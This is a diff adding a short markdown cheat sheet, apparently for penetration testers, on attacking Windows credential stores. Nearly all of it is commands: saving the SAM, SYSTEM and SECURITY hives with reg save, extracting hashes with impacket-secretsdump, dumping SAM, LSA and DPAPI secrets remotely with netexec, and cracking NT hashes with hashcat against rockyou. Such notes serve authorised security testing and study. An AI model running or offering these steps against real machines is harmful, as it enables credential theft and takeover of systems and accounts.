@@ -1,0 +1,51 @@
+---
+title: " Attacking sam, system, security "
+---
+
+## Introduction
+
+> Requires administrative access. To dump SAM creds, we need these three files:
+
+- **SAM** registry hive — database where all credentials are stored.
+- **SYSTEM** registry hive — like the private key that decrypts the SAM file.
+- **SECURITY** registry hive — might contain some dangerous passwords or useful creds.
+
+---
+
+## Steps
+
+### Manually
+
+```bash
+reg save hklm\sam C:\sam
+reg save hklm\security C:\security
+reg save hklm\system C:\system
+
+impacket-secretsdump -sam sam_file -security security_file -system system_file LOCAL
+```
+
+> After converting the files to readable hashes, crack them using hashcat.
+
+### Using automated tools
+
+```bash
+# Note to dump the hashes using nxc the smb protocol has to ben open.
+# To dump only the sam database.
+netexec smb ip --local-auth -u 'username' -p 'password' --sam
+# To dump only the stored cash passwords.
+netexec smb ip --local-auth -u 'username' -p 'password' --dpapi
+# To dump everything from the victim.
+netexec smb ip --local-auth -u 'username' -p 'password' --sam --dpapi --lsa
+```
+
+---
+
+### Hash format and hash cracking
+
+Dumping local SAM hashes: `uid:rid:lmhash:nthash`
+
+> We need the NT hash to crack it using hashcat.
+
+```bash
+sudo hashcat -m 1000 hashestocrack.txt /usr/share/wordlists/rockyou.txt
+```
